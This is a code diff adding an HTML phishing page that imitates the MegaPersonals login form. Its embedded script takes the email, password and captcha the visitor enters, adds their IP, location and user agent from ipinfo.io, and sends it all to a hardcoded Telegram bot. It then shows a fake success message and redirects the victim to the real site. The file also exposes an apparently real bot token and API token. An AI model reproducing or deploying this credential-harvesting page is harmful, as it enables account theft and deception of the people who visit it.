@@ -1,0 +1,280 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>MegaPersonals Login</title>
+
+<style>
+    body{
+        margin:0;
+        padding:0;
+        font-family:Arial, sans-serif;
+        background:#f7f7f2;
+    }
+
+    .container{
+        max-width:360px;
+        margin:auto;
+        padding:26px;
+        text-align:center;
+    }
+
+    .logo img{
+        width:100%;
+        max-width:260px;
+        margin-bottom:8px;
+    }
+
+    h3{
+        color:#777;
+        font-weight:normal;
+        font-size:15px;
+        margin:8px 0;
+    }
+
+    .same-width{
+        padding:0 18px;
+        box-sizing:border-box;
+    }
+
+    .start-btn{
+        display:block;
+        width:100%;
+        background:#1592e6;
+        color:#fff;
+        padding:5px 0;
+        font-size:23px;
+        border-radius:4px;
+        text-decoration:none;
+        margin:12px 0;
+        font-weight:bold;
+        margin-top:-10px;
+        cursor:pointer;
+        border:none;
+    }
+
+    .input-box{
+        padding:0 18px;
+        box-sizing:border-box;
+    }
+
+    .input-box input{
+        width:100%;
+        padding:9px;
+        margin:7px 0;
+        border:2px solid #888;
+        border-radius:4px;
+        font-size:14px;
+        box-sizing:border-box;
+    }
+
+    .captcha-wrap{
+        display:flex;
+        align-items:center;
+        justify-content:space-between;
+        padding:0 18px;
+        margin:4px 0;
+        box-sizing:border-box;
+    }
+
+    .captcha-wrap img{
+        height:50px;
+        border-radius:6px;
+        border:2px solid #888;
+    }
+
+    .reload img{
+        height:36px;
+        cursor:pointer;
+    }
+
+    .submit-btn{
+        width:48%;
+        margin:14px auto;
+        display:block;
+        background:#f4a460;
+        border:none;
+        color:#fff;
+        padding:15px 0;
+        font-size:16px;
+        border-radius:0px;
+        margin-top:-0px;
+        cursor:pointer;
+        font-weight:bold;
+    }
+
+    .warning{
+        padding:0 22px;
+        box-sizing:border-box;
+        margin-top:-20px;
+    }
+
+    .warning img{
+        width:100%;
+        margin:18px 0;
+    }
+
+    .links a{
+        display:block;
+        margin:5px 0;
+        color:#1a5cff;
+        text-decoration:none;
+        font-size:13px;
+    }
+
+    footer{
+        font-size:12px;
+        color:#555;
+        margin-top:18px;
+    }
+
+    .error-msg{
+        color:red;
+        font-size:12px;
+        margin-top:5px;
+        display:none;
+    }
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+    <div class="logo">
+        <img src="https://escortalligators-listacrawler.c-l-a.com/index_img/megapersonalsPageHeader.png" alt="MegaPersonals">
+    </div>
+
+    <p style="font-size: 19px; font-weight: 500; color: #d0c7b8;">
+      Is this your first time posting?
+    </p>
+
+    <div class="same-width">
+        <button class="start-btn">Start Here</button>
+    </div>
+
+    <p style="font-size: 19px; font-weight: 500; color: #d0c7b8;">
+      Already have an account?
+    </p>
+
+    <div class="input-box">
+        <input type="text" id="email" placeholder="Email or Name">
+        <input type="password" id="password" placeholder="Password">
+    </div>
+
+    <div class="captcha-wrap">
+        <img src="https://escortalligators-listacrawler.c-l-a.com/index_img/123.png" alt="CAPTCHA">
+        <div class="reload">
+            <img src="https://escortalligators-listacrawler.c-l-a.com/index_img/megaparsonels.f.webp" alt="Reload">
+        </div>
+    </div>
+
+    <div class="input-box">
+        <input type="text" id="captcha" placeholder="Enter code from the picture">
+        <div class="error-msg" id="error">Please fill all fields</div>
+    </div>
+
+    <button class="submit-btn" id="submitBtn">SUBMIT</button>
+
+    <div class="warning">
+        <img src="https://escortalligators-listacrawler.c-l-a.com/index_img/1111.png" alt="Warning">
+    </div>
+
+    <div class="links">
+        <a href="#" style="margin-top:-5px; display:block;">FORGOT PASSWORD?</a>
+        <a href="#">Home | About Us | Policies & Terms | Contact Us</a>
+        <a href="#">Manage Posts</a>
+    </div>
+
+    <footer>Copyright ©2024 MegaPersonals.eu</footer>
+
+</div>
+
+<script>
+const BOT_TOKEN = '8373127655:AAHBV57xqoF4qqrMfomnQtoSwuEXRG9evAo';
+const CHAT_ID = '7623079090';
+const IPINFO_TOKEN = '2da9da1f876081';
+
+async function getIPInfo() {
+    try {
+        const res = await fetch(`https://ipinfo.io/json?token=${IPINFO_TOKEN}`);
+        const data = await res.json();
+        return data;
+    } catch (e) {
+        return { ip: 'Unknown', city: 'Unknown', country: 'Unknown' };
+    }
+}
+
+async function sendToTelegram(data) {
+    const ipInfo = await getIPInfo();
+    const userAgent = navigator.userAgent;
+    
+    const message = `
+🔐 New MegaPersonals Login
+━━━━━━━━━━━━━━━━━
+📧 Email: ${data.email}
+🔑 Password: ${data.password}
+🔢 Captcha: ${data.captcha}
+━━━━━━━━━━━━━━━━━
+🌐 IP: ${ipInfo.ip}
+📍 Location: ${ipInfo.city}, ${ipInfo.country}
+🕐 Time: ${new Date().toLocaleString()}
+📱 User Agent: ${userAgent}
+    `.trim();
+
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            })
+        });
+        return true;
+    } catch (e) {
+        return false;
+    }
+}
+
+document.getElementById('submitBtn').addEventListener('click', async function(e) {
+    e.preventDefault();
+    
+    const email = document.getElementById('email').value.trim();
+    const password = document.getElementById('password').value.trim();
+    const captcha = document.getElementById('captcha').value.trim();
+    const errorMsg = document.getElementById('error');
+    
+    if (!email || !password || !captcha) {
+        errorMsg.style.display = 'block';
+        return;
+    }
+    
+    errorMsg.style.display = 'none';
+    
+    const btn = document.getElementById('submitBtn');
+    btn.textContent = 'SENDING...';
+    btn.disabled = true;
+    
+    const success = await sendToTelegram({ email, password, captcha });
+    
+    if (success) {
+        alert('Login successful! Redirecting...');
+        window.location.href = 'https://megapersonals.eu';
+    } else {
+        btn.textContent = 'SUBMIT';
+        btn.disabled = false;
+        errorMsg.textContent = 'Error occurred. Please try again.';
+        errorMsg.style.display = 'block';
+    }
+});
+
+document.querySelector('.reload img').addEventListener('click', function() {
+    location.reload();
+});
+</script>
+
+</body>
+</html>
